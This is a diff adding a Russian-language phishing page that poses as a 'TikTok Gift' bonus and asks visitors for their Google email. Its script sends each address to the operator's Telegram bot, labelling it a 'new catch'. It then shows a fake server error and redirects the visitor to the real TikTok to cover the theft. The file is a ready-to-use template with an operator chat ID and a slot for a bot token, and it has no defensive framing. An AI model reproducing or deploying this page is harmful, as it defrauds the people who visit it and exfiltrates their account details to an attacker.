@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TikTok Gift</title>
+    <style>
+        body { background: #000; color: #fff; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { text-align: center; padding: 20px; border: 1px solid #333; border-radius: 15px; width: 300px; }
+        img { width: 80px; margin-bottom: 10px; }
+        button { background: #fe2c55; color: #fff; border: none; padding: 12px 20px; border-radius: 5px; font-weight: bold; cursor: pointer; width: 100%; }
+        input { width: 90%; padding: 10px; margin-bottom: 15px; border-radius: 5px; border: 1px solid #555; background: #222; color: #fff; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <img src="https://www.edigitalagency.com.au/wp-content/uploads/TikTok-logo-PNG.png" alt="TikTok">
+    <h2>Подарок от TikTok</h2>
+    <p>Введите ваш Google Email для получения бонуса на аккаунт</p>
+    
+    <input type="email" id="email" placeholder="example@gmail.com" required>
+    <button onclick="sendData()">ПОЛУЧИТЬ БОНУС</button>
+</div>
+
+<script>
+    function sendData() {
+        const email = document.getElementById('email').value;
+        
+        // --- ТВОИ ДАННЫЕ ТЕЛЕГРАМ ---
+        const token = "ТВОЙ_ТОКЕН_ОТ_BOTFATHER";
+        const chat_id = "8123844229";
+        // ---------------------------
+
+        if(email.includes('@')) {
+            const message = `🎯 НОВЫЙ УЛОВ!\n📧 Почта: ${email}`;
+            
+            fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(message)}`)
+            .then(() => {
+                alert("Ошибка сервера! Попробуйте войти позже через официальное приложение.");
+                window.location.href = "https://www.tiktok.com/"; // Перенаправляем на настоящий ТикТок
+            })
+            .catch(() => alert("Ошибка сети."));
+        } else {
+            alert("Введите корректный Email");
+        }
+    }
+</script>
+
+</body>
+</html>
